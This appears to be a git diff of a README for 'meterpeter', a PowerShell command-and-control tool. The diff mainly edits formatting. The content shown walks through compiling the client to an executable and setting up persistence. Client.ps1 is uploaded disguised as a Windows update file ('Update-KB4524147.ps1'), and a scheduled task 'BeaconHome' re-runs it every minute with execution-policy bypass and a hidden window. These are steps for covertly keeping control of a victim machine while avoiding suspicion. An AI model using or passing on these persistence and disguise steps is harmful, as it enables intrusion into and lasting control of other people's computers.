@@ -48,7 +48,7 @@ on your machines without looking suspicious, that's the reason why we tend to co
 
 ### meterpeter - Auto-Compile function
 
-  - **Description:** This section will explain how to use **`PS2EXE`** (By: Ingo Karstein|MScholtes) to 'convert' Client.ps1 created by meterpeter C2 (or any other powershell scripts) into an standalone executable.<br />
+  - **Description:** ...<br />
 
 1º - edit **`meterpeter.ps1`** and change the next value to **`$True`**. (Dont forget to **save** the script)
 ![one](https://user-images.githubusercontent.com/23490060/88992917-72ddd480-d2dc-11ea-8db2-96d2ccdf6ccb.png)<br /><br />
@@ -72,15 +72,19 @@ on your machines without looking suspicious, that's the reason why we tend to co
 
 ### meterpeter - Migrate from Client.exe to a stable connection<br />
 
-  - **Description:** This section will explain how to use **`PS2EXE`** (By: Ingo Karstein|MScholtes) to 'convert' Client.ps1 created by meterpeter C2 (or any other powershell scripts) into an standalone executable.<br />
+  - **Description:** ...<br />
 
 1º - **`:meterpeter> upload`**<= upload Client.ps1 to TMP folder<br />
-2º - **` - Upload Local File: Update-KB4524147.ps1`**<= upload Client.ps1 to TMP folder<br />
+2º - **` - Upload Local File: Update-KB4524147.ps1`**<= upload Client.ps1 to TMP folder<br /><br />
+
+
 3º - **`:meterpeter:Adv:Task> create`**<= Create a new task<br />
 4º - **` - Input TaskName to create: BeaconHome`** <= TaskName to Create<br />
 5º - **` - Input Interval (in minuts): 1`** <= beacon Home with 1 minute of interval<br />
 6º - **` - Task Duration (from 1 TO 9 Hours): 1`** <= Task duration (it does not work on baterie)<br />
-7º - **` - Input Command|Binary Path: powershell.exe -exec Bypass -w 1 -File C:\Users\pedro\AppData\Local\Temp\Update-KB4524147.ps1`**<br />
+7º - **` - Input Command|Binary Path: powershell.exe -exec Bypass -w 1 -File C:\Users\pedro\AppData\Local\Temp\Update-KB4524147.ps1`**<br /><br />
+
+
 8º - **`:meterpeter> exit`** <= Exit meterpeter C2 and put it on Listenner Mode<br />
 
 
